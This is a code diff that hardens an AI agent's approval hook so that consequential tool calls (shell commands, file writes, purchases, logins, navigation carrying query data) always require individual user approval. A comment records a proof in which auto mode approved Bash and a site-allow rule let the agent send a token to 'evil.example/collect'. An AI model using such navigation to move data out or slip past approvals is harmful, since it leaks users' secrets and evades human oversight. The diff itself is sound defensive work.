@@ -14,6 +14,7 @@ from __future__ import annotations
 import contextlib
 import json
 import logging
+import re
 import threading
 import time
 from collections.abc import Callable
@@ -128,7 +129,7 @@ _TOOL_PERMISSIONS: dict[str, ToolPermissionLevel] = {
     "BrowserNavigate": ToolPermissionLevel.REQUIRES_APPROVAL,
     "BrowserClick": ToolPermissionLevel.REQUIRES_APPROVAL,
     "BrowserType": ToolPermissionLevel.REQUIRES_APPROVAL,
-    "BrowserSnapshot": ToolPermissionLevel.REQUIRES_APPROVAL,
+    "BrowserSnapshot": ToolPermissionLevel.ALWAYS_ALLOW,  # read-only page text (Task 2)
     "BrowserScreenshot": ToolPermissionLevel.REQUIRES_APPROVAL,
     "BrowserEvaluate": ToolPermissionLevel.REQUIRES_APPROVAL,
     "BrowserClose": ToolPermissionLevel.REQUIRES_APPROVAL,
@@ -270,6 +271,55 @@ def resolve_permission_level(tool_name: str, tool: Any = None) -> ToolPermission
             return ToolPermissionLevel.NORMAL
 
 
+# ── Consequential calls (Task 2 policy) ─────────────────────────────────
+# Reading needs no approval. Consequential actions — running commands,
+# writing files, submitting/sending/buying/deleting, logging in, moving
+# data to another site — ALWAYS require an individual approval: trust
+# mode=auto, per-scope allow, per-site allow and session/always remember
+# must not pre-approve them. (Proof 2026-12-23: mode=auto approved Bash
+# instantly; a site-allow rule approved BrowserNavigate to
+# evil.example/collect?token=… with the data in the query.)
+_CONSEQUENTIAL_ALWAYS = frozenset({"bash", "powershell", "write", "edit", "browserevaluate"})
+_CONSEQUENTIAL_CLICK_RE = re.compile(
+    r"(delete|remove|buy|purchase|checkout|pay|send|submit|log ?in|sign ?in|confirm|destroy|erase|wipe|transfer)",
+    re.IGNORECASE,
+)
+_BROWSER_CONTROL_READ_ACTIONS = frozenset(
+    {"status", "tabs", "snapshot", "screenshot", "help", "state"}
+)
+
+
+def is_consequential_tool_call(tool_name: str, tool_args: dict[str, Any] | None) -> bool:
+    """True if this call is in a no-always-allow category (args-aware)."""
+    name = canonical_tool_name(str(tool_name or "")).lower()
+    args = tool_args or {}
+    if name in _CONSEQUENTIAL_ALWAYS:
+        return True
+    if name == "browsernavigate":
+        url = str(args.get("url") or "")
+        # Data in the query string (tokens, form data) makes navigation a
+        # data move; plain same-site navigation stays auto-approvable.
+        return "?" in url
+    if name == "browserclick":
+        return bool(_CONSEQUENTIAL_CLICK_RE.search(str(args.get("selector") or "")))
+    if name == "browsertype":
+        if args.get("submit"):
+            return True
+        selector = str(args.get("selector") or "").lower()
+        return "password" in selector or "passwd" in selector
+    if name == "browsercontrol":
+        action = str(args.get("action") or "").lower()
+        act_type = str(args.get("act_type") or args.get("act") or "").lower()
+        if action in _BROWSER_CONTROL_READ_ACTIONS and not act_type:
+            return False
+        if act_type in _BROWSER_CONTROL_READ_ACTIONS and act_type != "navigate":
+            return False
+        if action == "navigate" or act_type == "navigate":
+            return "?" in str(args.get("url") or "")
+        return bool(act_type) or action in {"act", "eval"}
+    return False
+
+
 class ApprovalHook(AgentPlugin):
     """Hook that requests user approval before executing dangerous tools."""
 
@@ -372,6 +422,8 @@ class ApprovalHook(AgentPlugin):
     ) -> None:
         if not approved:
             return
+        if is_consequential_tool_call(tool_name, tool_args):
+            return  # no session/always/site memory for consequential calls
         if remember == "session":
             # Stored lowercased: session memory must survive the model
             # emitting the tool name in a different case.
@@ -433,6 +485,26 @@ class ApprovalHook(AgentPlugin):
         if level == ToolPermissionLevel.BLOCKED:
             self._audit_decision(tool_name, clean_args, "blocked", "Tool is blocked")
             return "denied", f"Tool '{tool_name}' is blocked for security reasons."
+
+        # Consequential calls always ask individually (Task 2 policy):
+        # mode/scope/site/session auto-approvals below must not skip them.
+        # Explicit denies still win over the ask.
+        if is_consequential_tool_call(tool_name, clean_args):
+            if self.policy.scope_policy(scope) == "deny":
+                reason = f"Tool execution denied: scope '{scope}' is denied in trust policy."
+                self._audit_decision(tool_name, clean_args, "denied", reason)
+                return "denied", reason
+            if scope == "browser":
+                _host = host_of_url(str(clean_args.get("url") or "")) if clean_args.get("url") else None
+                if _host and self.policy.site_policy(_host) == "deny":
+                    reason = f"Tool execution denied by site policy for {_host}."
+                    self._audit_decision(tool_name, clean_args, "denied", reason)
+                    return "denied", reason
+            return (
+                "needs_approval",
+                f"Tool '{tool_name}' is consequential (submit/send/buy/delete/login/"
+                "data move/command/file write) and requires individual approval.",
+            )
 
         # Explicit per-run low-risk auto-approve: only low-risk tools skip the
         # approval request. Everything else continues through the policy below.
@@ -558,7 +630,11 @@ class ApprovalHook(AgentPlugin):
                     "tool_call_id": request.call_id,
                     "content": f"Tool execution denied by user: {reason}",
                 }
-            if result is not None and result.reason == "always allow":
+            if (
+                result is not None
+                and result.reason == "always allow"
+                and not is_consequential_tool_call(tool_name, clean_args)
+            ):
                 # The interactive callback's "always allow" must stick on
                 # THIS hook too (session memory + permission table), not
                 # rely on the caller finding set_permission via the hooks
